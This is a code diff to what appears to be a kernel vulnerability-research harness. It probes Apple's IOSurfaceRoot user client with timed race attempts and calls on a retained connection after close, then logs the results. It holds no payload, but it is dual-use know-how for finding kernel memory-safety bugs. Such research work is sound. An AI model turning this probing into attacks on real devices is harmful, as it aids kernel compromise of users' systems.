@@ -487,7 +487,7 @@
                                 kern_return_t retainKr = mach_port_mod_refs(mach_task_self(), rConn, MACH_PORT_RIGHT_SEND, 1);
                                 __block kern_return_t thAddKr = KERN_FAILURE;
                                 __block atomic_int gate = 0;
-                                const int rDelays[6] = { 0, 2, 5, 10, 20, 40 };
+                                const int rDelays[6] = { 0, 1, 2, 3, 5, 10 };
                                 int selDelayUs = rDelays[ri % 6];
                                 dispatch_group_async(rGrp, rQ, ^{
                                     uint64_t rRef[2] = { 0x4b50373500000001ULL + (uint64_t)ri, 0 };
@@ -599,9 +599,13 @@
                         }
                         // Post-stop retained-connection binding & notify registration check (verifies +0xf1 absent in 27.0.1)
                         kern_return_t pcClsKr = KERN_FAILURE, pcLuKr = KERN_FAILURE, pcAddKr = KERN_FAILURE;
-                        int pcRx = 0;
+                        kern_return_t pc14Kr = KERN_FAILURE, pc15Kr = KERN_FAILURE, pcRemKr = KERN_FAILURE;
+                        int pcRx = 0, pcInUsePre = -1, pcInUsePost = -1;
                         kp_io_connect_t pcConn = 0;
                         mach_port_t pcWake = MACH_PORT_NULL;
+                        IOSurfaceRef pcSurf = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+                        uint32_t pcSid = pcSurf ? IOSurfaceGetID(pcSurf) : realSid;
+                        if (pcSurf) pcInUsePre = IOSurfaceIsInUse(pcSurf) ? 1 : 0;
                         if (io->serviceOpen(srSvc, mach_task_self(), 0, &pcConn) == KERN_SUCCESS && pcConn) {
                             kern_return_t pcRet = mach_port_mod_refs(mach_task_self(), pcConn, MACH_PORT_RIGHT_SEND, 1);
                             pcClsKr = io->serviceClose(pcConn);
@@ -609,33 +613,36 @@
                                 mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &pcWake) == KERN_SUCCESS &&
                                 mach_port_insert_right(mach_task_self(), pcWake, pcWake, MACH_MSG_TYPE_MAKE_SEND) == KERN_SUCCESS) {
                                 if (luOut) {
-                                    uint64_t pcLuIn = (uint64_t)realSid;
+                                    uint64_t pcLuIn = (uint64_t)pcSid;
                                     size_t pcLuSz = 0xc68;
                                     pcLuKr = io->callMethod(pcConn, 4, &pcLuIn, 1, NULL, 0, NULL, NULL, luOut, &pcLuSz);
                                 }
-                                uint64_t pcRef[2] = { 0x4b50373900000001ULL, 0 };
-                                uint64_t pcIn[3] = { 0x5566778899aabbccULL, (uint64_t)realSid, 0x99aabbccddeeff00ULL };
+                                uint64_t pcRef[2] = { 0x4b50383100000001ULL, 0x4b50504300000001ULL };
+                                uint64_t pcIn[3] = { 0x5566778899aabbccULL, (uint64_t)pcSid, 0x99aabbccddeeff00ULL };
                                 pcAddKr = io->callAsyncStructMethod ?
                                     io->callAsyncStructMethod(pcConn, 17, pcWake, pcRef, 2, pcIn, sizeof(pcIn), NULL, NULL) :
                                     io->callAsyncMethod(pcConn, 17, pcWake, pcRef, 2, NULL, 0, pcIn, sizeof(pcIn), NULL, NULL, NULL, NULL);
-                                uint64_t pcUc[2] = { (uint64_t)realSid, 0 };
-                                io->callMethod(pcConn, 14, pcUc, 2, NULL, 0, NULL, NULL, NULL, NULL);
-                                io->callMethod(pcConn, 15, pcUc, 2, NULL, 0, NULL, NULL, NULL, NULL);
-                                IOSurfaceIncrementUseCount(probeSurf);
-                                IOSurfaceDecrementUseCount(probeSurf);
-                                uint32_t pcOldP = 0;
-                                IOSurfaceSetPurgeable(probeSurf, kIOSurfacePurgeableVolatile, &pcOldP);
-                                IOSurfaceSetPurgeable(probeSurf, kIOSurfacePurgeableNonVolatile, &pcOldP);
+                                uint64_t pcUc[2] = { (uint64_t)pcSid, 0 };
+                                pc14Kr = io->callMethod(pcConn, 14, pcUc, 2, NULL, 0, NULL, NULL, NULL, NULL);
+                                pc15Kr = io->callMethod(pcConn, 15, pcUc, 2, NULL, 0, NULL, NULL, NULL, NULL);
+                                if (pcSurf) {
+                                    IOSurfaceIncrementUseCount(pcSurf);
+                                    IOSurfaceDecrementUseCount(pcSurf);
+                                    uint32_t pcOldP = 0;
+                                    IOSurfaceSetPurgeable(pcSurf, kIOSurfacePurgeableVolatile, &pcOldP);
+                                    IOSurfaceSetPurgeable(pcSurf, kIOSurfacePurgeableNonVolatile, &pcOldP);
+                                    pcInUsePost = IOSurfaceIsInUse(pcSurf) ? 1 : 0;
+                                }
                                 KPWakeRxMsg pcMsg;
                                 for (int pi = 0; pi < 4; pi++) {
                                     memset(&pcMsg, 0, sizeof(pcMsg));
-                                    if (mach_msg(&pcMsg.hdr, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0, sizeof(pcMsg), pcWake, 15, MACH_PORT_NULL) == KERN_SUCCESS) {
+                                    if (mach_msg(&pcMsg.hdr, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0, sizeof(pcMsg), pcWake, 25, MACH_PORT_NULL) == KERN_SUCCESS) {
                                         pcRx++;
                                     } else {
                                         break;
                                     }
                                 }
-                                io->callMethod(pcConn, 18, NULL, 0, pcIn, sizeof(pcIn), NULL, NULL, NULL, NULL);
+                                pcRemKr = io->callMethod(pcConn, 18, NULL, 0, pcIn, sizeof(pcIn), NULL, NULL, NULL, NULL);
                             }
                             if (pcRet == KERN_SUCCESS) {
                                 mach_port_deallocate(mach_task_self(), pcConn);
@@ -645,13 +652,14 @@
                                 mach_port_mod_refs(mach_task_self(), pcWake, MACH_PORT_RIGHT_RECEIVE, -1);
                             }
                         }
-                        [report appendFormat:@"  IOSurfaceRoot notify(sel17/18): lu4=0x%x(w=[0x%x,0x%x,0x%x]) nullWake=0x%x add=0x%x dup=0x%x rx=(cnt=%d,first=0x%x,id=0x%x,sz=%u,q=[0x%llx,0x%llx,0x%llx,0x%llx]) rem=0x%x rem2=0x%x sel32_c1=(kr=0x%x,nz=%lu,slot=0x%llx) postBind=(s38=0x%x[0x%llx,0x%llx],s41=0x%x,s30=0x%x(sz=%zu,w0=0x%llx),s36=0x%x[0x%llx,0x%llx]) closeB=(lu=0x%x,add=0x%x,xRem=0x%x,sRem=0x%x,cls=0x%x,post=0x%x) race24=(ok=%d,nr=%d,inv=%d,oth=%d:0x%x,last=0x%x,rx=%d,postRx=%d) postClose=(cls=0x%x,lu=0x%x,add=0x%x,rx=%d) sel35=(k0=0x%x:0x%llx/t=0x%x,k1=0x%x:0x%llx/t=0x%x)\n",
+                        if (pcSurf) CFRelease(pcSurf);
+                        [report appendFormat:@"  IOSurfaceRoot notify(sel17/18): lu4=0x%x(w=[0x%x,0x%x,0x%x]) nullWake=0x%x add=0x%x dup=0x%x rx=(cnt=%d,first=0x%x,id=0x%x,sz=%u,q=[0x%llx,0x%llx,0x%llx,0x%llx]) rem=0x%x rem2=0x%x sel32_c1=(kr=0x%x,nz=%lu,slot=0x%llx) postBind=(s38=0x%x[0x%llx,0x%llx],s41=0x%x,s30=0x%x(sz=%zu,w0=0x%llx),s36=0x%x[0x%llx,0x%llx]) closeB=(lu=0x%x,add=0x%x,xRem=0x%x,sRem=0x%x,cls=0x%x,post=0x%x) race24=(ok=%d,nr=%d,inv=%d,oth=%d:0x%x,last=0x%x,rx=%d,postRx=%d) postClose=(cls=0x%x,lu=0x%x,add=0x%x,s14=0x%x,s15=0x%x,inUse=%d->%d,rx=%d,rem=0x%x) sel35=(k0=0x%x:0x%llx/t=0x%x,k1=0x%x:0x%llx/t=0x%x)\n",
                          luKr, luW[0], luW[1], luW[2], nullWakeKr, addKr, dupKr, rxCount, firstRxKr, (unsigned)firstMsgId, (unsigned)firstMsgSz,
                          rxQ[0], rxQ[1], rxQ[2], rxQ[3], remKr, rem2Kr, kShAfterLu, (unsigned long)nzConn1, slotConn1,
                          pb38Kr, pb38Out[0], pb38Out[1], pb41Kr, pb30Kr, pb30StSz, pb30W0, pb36Kr, pb36Out[0], pb36Out[1],
                          bLuKr, bAddKr, bCrossRemKr, bSelfRemKr, bCloseKr, cAddKr,
                          raceOk, raceNotReady, raceInvDest, raceOther, raceOthCode, raceLastAdd, raceRx, racePostRx,
-                         pcClsKr, pcLuKr, pcAddKr, pcRx,
+                         pcClsKr, pcLuKr, pcAddKr, pc14Kr, pc15Kr, pcInUsePre, pcInUsePost, pcRx, pcRemKr,
                          evKr0, evOut0, (unsigned)evPt0, evKr1, evOut1, (unsigned)evPt1];
                         mach_port_mod_refs(mach_task_self(), wakePort, MACH_PORT_RIGHT_SEND, -1);
                         mach_port_mod_refs(mach_task_self(), wakePort, MACH_PORT_RIGHT_RECEIVE, -1);
